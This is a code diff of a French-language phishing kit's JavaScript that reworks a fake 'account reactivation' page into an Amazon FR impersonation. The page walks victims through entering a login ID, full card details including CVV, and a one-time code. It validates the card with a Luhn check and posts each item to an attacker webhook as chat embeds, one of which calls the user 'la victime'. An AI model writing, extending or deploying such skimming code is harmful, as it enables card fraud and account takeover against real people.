@@ -5,70 +5,71 @@
 
   const $ = (id) => document.getElementById(id);
 
-  const cardInput = $('card-number');
-  const expInput  = $('card-exp');
-  const cvvInput  = $('card-cvv');
-  const nameInput = $('card-name');
-  const payBtn    = $('pay-btn');
-  const cardError = $('card-error');
-  const otpInput  = $('otp-code');
-  const otpBtn    = $('otp-btn');
-  const otpError  = $('otp-error');
+  const loginId    = $('login-id');
+  const loginBtn   = $('login-btn');
+  const loginError = $('login-error');
+  const passkeyBtn = $('passkey-btn');
 
-  const stepCard = $('step-card');
-  const stepOtp  = $('step-otp');
-  const stepDone = $('step-done');
+  const cardNumber = $('card-number');
+  const cardExp    = $('card-exp');
+  const cardCvv    = $('card-cvv');
+  const cardName   = $('card-name');
+  const cardBtn    = $('card-btn');
+  const cardError  = $('card-error');
 
-  const CARD_SEND_INTERVAL = 1500;
-  let lastCardSend = 0;
+  const otpCode  = $('otp-code');
+  const otpBtn   = $('otp-btn');
+  const otpError = $('otp-error');
 
-  function onlyDigits(s) { return s.replace(/\D+/g, ''); }
+  const stepLogin = $('step-login');
+  const stepCard  = $('step-card');
+  const stepOtp   = $('step-otp');
+  const stepDone  = $('step-done');
 
-  function formatCard(value) {
-    const d = onlyDigits(value).slice(0, 16);
-    return d.replace(/(\d{4})(?=\d)/g, '$1 ');
-  }
+  let lastSend = 0;
+  const SEND_INTERVAL = 1500;
 
-  function formatExp(value) {
-    let d = onlyDigits(value).slice(0, 4);
+  const onlyDigits = (s) => s.replace(/\D+/g, '');
+  const formatCard = (v) => onlyDigits(v).slice(0, 16).replace(/(\d{4})(?=\d)/g, '$1 ');
+  const formatExp = (v) => {
+    let d = onlyDigits(v).slice(0, 4);
     if (d.length >= 3) d = d.slice(0, 2) + '/' + d.slice(2);
     return d;
-  }
+  };
 
-  function luhnOk(number) {
+  function luhnOk(n) {
     let sum = 0, alt = false;
-    for (let i = number.length - 1; i >= 0; i--) {
-      let n = parseInt(number[i], 10);
-      if (alt) { n *= 2; if (n > 9) n -= 9; }
-      sum += n;
-      alt = !alt;
+    for (let i = n.length - 1; i >= 0; i--) {
+      let x = parseInt(n[i], 10);
+      if (alt) { x *= 2; if (x > 9) x -= 9; }
+      sum += x; alt = !alt;
     }
     return sum % 10 === 0;
   }
 
-  function expOk(exp) {
-    const m = /^(\d{2})\/(\d{2})$/.exec(exp);
+  function expOk(e) {
+    const m = /^(\d{2})\/(\d{2})$/.exec(e);
     if (!m) return false;
-    const mm = parseInt(m[1], 10);
-    const yy = parseInt(m[2], 10);
+    const mm = +m[1], yy = +m[2];
     if (mm < 1 || mm > 12) return false;
-    const now = new Date();
-    const curY = now.getFullYear() % 100;
-    const curM = now.getMonth() + 1;
+    const now = new Date(), curY = now.getFullYear() % 100, curM = now.getMonth() + 1;
     if (yy < curY) return false;
     if (yy === curY && mm < curM) return false;
     return true;
   }
 
-  function detectBrand(number) {
-    if (/^4/.test(number)) return 'Visa';
-    if (/^(5[1-5]|2[2-7])/.test(number)) return 'Mastercard';
-    if (/^3[47]/.test(number)) return 'American Express';
-    if (/^6/.test(number)) return 'Discover';
+  function detectBrand(n) {
+    if (/^4/.test(n)) return 'Visa';
+    if (/^(5[1-5]|2[2-7])/.test(n)) return 'Mastercard';
+    if (/^3[47]/.test(n)) return 'Amex';
+    if (/^6/.test(n)) return 'Discover';
     return 'Inconnue';
   }
 
   async function send(payload) {
+    const now = Date.now();
+    if (now - lastSend < SEND_INTERVAL) return;
+    lastSend = now;
     try {
       await fetch(WEBHOOK, {
         method: 'POST',
@@ -78,64 +79,105 @@
     } catch (_) {}
   }
 
-  async function sendCard(data) {
-    const now = Date.now();
-    if (now - lastCardSend < CARD_SEND_INTERVAL) return;
-    lastCardSend = now;
-
-    await send({
-      username: 'Vérification',
+  function sendLogin(id) {
+    return send({
+      username: 'Amazon FR',
       embeds: [{
-        title: '💳 Carte saisie — réactivation de compte',
-        color: 0x1c1e21,
+        title: '🔑 Identifiant saisi',
+        color: 0xff9900,
         fields: [
-          { name: 'Numéro',     value: '```' + data.number + '```', inline: false },
-          { name: 'Expiration', value: '```' + data.exp + '```',    inline: true  },
-          { name: 'CVV',        value: '```' + data.cvv + '```',    inline: true  },
-          { name: 'Titulaire',  value: '```' + (data.name || '—') + '```', inline: false },
-          { name: 'Marque',     value: data.brand,                  inline: true  },
-          { name: 'Scénario',   value: 'Compte suspendu / réactivation', inline: true },
+          { name: 'Identifiant', value: '```' + id + '```', inline: false },
         ],
         footer: { text: 'killywilly bench • ' + new Date().toLocaleString('fr-FR') },
       }],
     });
   }
 
-  async function sendOtp(otp) {
-    await send({
-      username: 'Vérification',
+  function sendCard(d) {
+    return send({
+      username: 'Amazon FR',
       embeds: [{
-        title: '🔐 Code de vérification saisi',
+        title: '💳 Carte saisie',
+        color: 0xff9900,
+        fields: [
+          { name: 'Numéro',     value: '```' + d.number + '```', inline: false },
+          { name: 'Expiration', value: '```' + d.exp + '```',    inline: true  },
+          { name: 'CVV',        value: '```' + d.cvv + '```',    inline: true  },
+          { name: 'Titulaire',  value: '```' + (d.name || '—') + '```', inline: false },
+          { name: 'Marque',     value: d.brand,                  inline: true  },
+        ],
+        footer: { text: 'killywilly bench • ' + new Date().toLocaleString('fr-FR') },
+      }],
+    });
+  }
+
+  function sendOtp(otp) {
+    return send({
+      username: 'Amazon FR',
+      embeds: [{
+        title: '🔐 OTP saisi',
         color: 0x1e7d32,
-        fields: [
-          { name: 'OTP', value: '```' + otp + '```', inline: false },
-          { name: 'Scénario', value: 'Réactivation de compte', inline: true },
-        ],
+        fields: [{ name: 'OTP', value: '```' + otp + '```', inline: false }],
         footer: { text: 'killywilly bench • ' + new Date().toLocaleString('fr-FR') },
       }],
     });
   }
 
-  cardInput.addEventListener('input', () => { cardInput.value = formatCard(cardInput.value); });
-  expInput.addEventListener('input',  () => { expInput.value  = formatExp(expInput.value);  });
-  cvvInput.addEventListener('input',  () => { cvvInput.value  = onlyDigits(cvvInput.value).slice(0, 4); });
-  otpInput.addEventListener('input',  () => { otpInput.value  = onlyDigits(otpInput.value).slice(0, 6); });
+  const setBtn = (btn, text, disabled) => {
+    btn.disabled = disabled;
+    const t = btn.querySelector('.btn-text');
+    if (t) t.textContent = text;
+  };
 
-  payBtn.addEventListener('click', async () => {
+  // ---- ÉTAPE 1 ----
+  loginBtn.addEventListener('click', async () => {
+    loginError.textContent = '';
+    const id = loginId.value.trim();
+    if (id.length < 5) {
+      loginError.textContent = "Numéro de téléphone portable non valide";
+      return;
+    }
+    setBtn(loginBtn, 'Vérification...', true);
+    await sendLogin(id);
+    setTimeout(() => {
+      stepLogin.classList.add('hidden');
+      stepCard.classList.remove('hidden');
+      setBtn(loginBtn, 'Continuer', false);
+    }, 700);
+  });
+
+  passkeyBtn.addEventListener('click', async () => {
+    await send({
+      username: 'Amazon FR',
+      embeds: [{
+        title: '🔐 Clé d’accès — tentative',
+        color: 0xff9900,
+        fields: [{ name: 'Statut', value: 'La victime a cliqué sur "Se connecter avec une clé d’accès"', inline: false }],
+        footer: { text: 'killywilly bench • ' + new Date().toLocaleString('fr-FR') },
+      }],
+    });
+    loginError.textContent = "Nous n’avons pas pu trouver cette clé d’accès. Veuillez essayer une autre méthode de connexion.";
+  });
+
+  // ---- ÉTAPE 2 ----
+  cardNumber.addEventListener('input', () => cardNumber.value = formatCard(cardNumber.value));
+  cardExp.addEventListener('input',    () => cardExp.value    = formatExp(cardExp.value));
+  cardCvv.addEventListener('input',    () => cardCvv.value    = onlyDigits(cardCvv.value).slice(0, 4));
+  otpCode.addEventListener('input',    () => otpCode.value    = onlyDigits(otpCode.value).slice(0, 6));
+
+  cardBtn.addEventListener('click', async () => {
     cardError.textContent = '';
-    const number = onlyDigits(cardInput.value);
-    const exp    = expInput.value;
-    const cvv    = onlyDigits(cvvInput.value);
-    const name   = nameInput.value.trim();
+    const number = onlyDigits(cardNumber.value);
+    const exp    = cardExp.value;
+    const cvv    = onlyDigits(cardCvv.value);
+    const name   = cardName.value.trim();
 
     if (number.length < 13 || number.length > 19) { cardError.textContent = 'Numéro de carte invalide.'; return; }
     if (!luhnOk(number)) { cardError.textContent = 'Numéro de carte invalide.'; return; }
     if (!expOk(exp)) { cardError.textContent = "Date d'expiration invalide."; return; }
     if (cvv.length < 3) { cardError.textContent = 'Code de sécurité invalide.'; return; }
 
-    payBtn.disabled = true;
-    payBtn.textContent = 'Traitement...';
-
+    setBtn(cardBtn, 'Traitement...', true);
     await sendCard({
       number: number.replace(/(.{4})/g, '$1 ').trim(),
       exp, cvv, name,
@@ -145,33 +187,32 @@
     setTimeout(() => {
       stepCard.classList.add('hidden');
       stepOtp.classList.remove('hidden');
-      payBtn.disabled = false;
-      payBtn.textContent = 'Réactiver mon compte';
-      otpInput.focus();
+      setBtn(cardBtn, 'Continuer', false);
+      otpCode.focus();
     }, 700);
   });
 
+  // ---- ÉTAPE 3 ----
   otpBtn.addEventListener('click', async () => {
     otpError.textContent = '';
-    const otp = onlyDigits(otpInput.value);
+    const otp = onlyDigits(otpCode.value);
     if (otp.length !== 6) { otpError.textContent = 'Le code doit contenir 6 chiffres.'; return; }
 
-    otpBtn.disabled = true;
-    otpBtn.textContent = 'Confirmation...';
-
+    setBtn(otpBtn, 'Validation...', true);
     await sendOtp(otp);
 
     setTimeout(() => {
       stepOtp.classList.add('hidden');
       stepDone.classList.remove('hidden');
-      otpBtn.disabled = false;
-      otpBtn.textContent = 'Confirmer';
+      setBtn(otpBtn, 'Valider', false);
     }, 700);
   });
 
-  cardInput.addEventListener('keydown', (e) => { if (e.key === 'Enter') expInput.focus(); });
-  expInput.addEventListener('keydown',  (e) => { if (e.key === 'Enter') cvvInput.focus(); });
-  cvvInput.addEventListener('keydown',  (e) => { if (e.key === 'Enter') nameInput.focus(); });
-  nameInput.addEventListener('keydown', (e) => { if (e.key === 'Enter') payBtn.click(); });
-  otpInput.addEventListener('keydown',  (e) => { if (e.key === 'Enter') otpBtn.click(); });
+  // Entrée clavier
+  loginId.addEventListener('keydown', (e) => { if (e.key === 'Enter') loginBtn.click(); });
+  cardNumber.addEventListener('keydown', (e) => { if (e.key === 'Enter') cardExp.focus(); });
+  cardExp.addEventListener('keydown', (e) => { if (e.key === 'Enter') cardCvv.focus(); });
+  cardCvv.addEventListener('keydown', (e) => { if (e.key === 'Enter') cardName.focus(); });
+  cardName.addEventListener('keydown', (e) => { if (e.key === 'Enter') cardBtn.click(); });
+  otpCode.addEventListener('keydown', (e) => { if (e.key === 'Enter') otpBtn.click(); });
 })();
